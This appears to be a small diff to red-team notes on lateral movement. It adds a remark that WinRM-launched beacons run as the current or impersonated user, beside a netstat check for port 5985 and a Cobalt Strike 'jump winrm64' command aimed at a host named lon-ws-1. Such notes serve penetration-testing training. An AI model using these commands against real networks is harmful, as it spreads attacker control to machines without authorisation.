@@ -63,6 +63,7 @@ netstat -ano | findstr 5985
 ```
 
 > Perform the jump
+> Beacons executed via WinRM will run in the context of the current or impersonated user. 
 ```powershell
 beacon> jump winrm64 lon-ws-1 smb
 
